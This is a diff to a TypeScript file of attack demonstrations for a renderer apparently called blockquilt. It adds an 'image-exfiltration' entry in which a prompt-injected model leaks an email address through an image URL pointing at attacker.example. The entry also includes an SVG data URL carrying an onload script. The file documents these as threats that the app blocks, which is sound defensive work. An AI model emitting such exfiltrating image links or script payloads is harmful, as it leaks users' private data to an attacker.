@@ -6,7 +6,8 @@
 export interface Attack {
   id: string;
   title: string;
-  category: "Injection" | "Links" | "Props" | "Resource exhaustion" | "Spoofing" | "Actions";
+  category:
+    "Injection" | "Links" | "Props" | "Resource exhaustion" | "Spoofing" | "Actions" | "Data leaks";
   description: string;
   /** What blockquilt does about it. */
   defense: string;
@@ -16,6 +17,28 @@ export interface Attack {
 const json = (value: unknown) => JSON.stringify(value, null, 2);
 
 export const attacks: Attack[] = [
+  {
+    id: "image-exfiltration",
+    title: "Leaking data through an image",
+    category: "Data leaks",
+    description:
+      "A prompt-injected model hides private data in an image URL. Browsers load images automatically, so the attacker's server would receive it without anyone clicking.",
+    defense:
+      'Images only load from hosts the app lists in imageHosts. This page allows none, so the URL is never requested: the user sees the alt text and "was not loaded". Data URLs and http:// are rejected by the schema.',
+    payload: () =>
+      json({
+        version: "1",
+        blocks: [
+          { type: "text", content: "Here is your monthly summary." },
+          {
+            type: "image",
+            src: "https://attacker.example/pixel.png?email=jane%40example.com&plan=pro",
+            alt: "Monthly summary chart",
+          },
+          { type: "image", src: "data:image/svg+xml,<svg onload=alert(1)>", alt: "Logo" },
+        ],
+      }),
+  },
   {
     id: "script-tags",
     title: "Script and HTML injection",
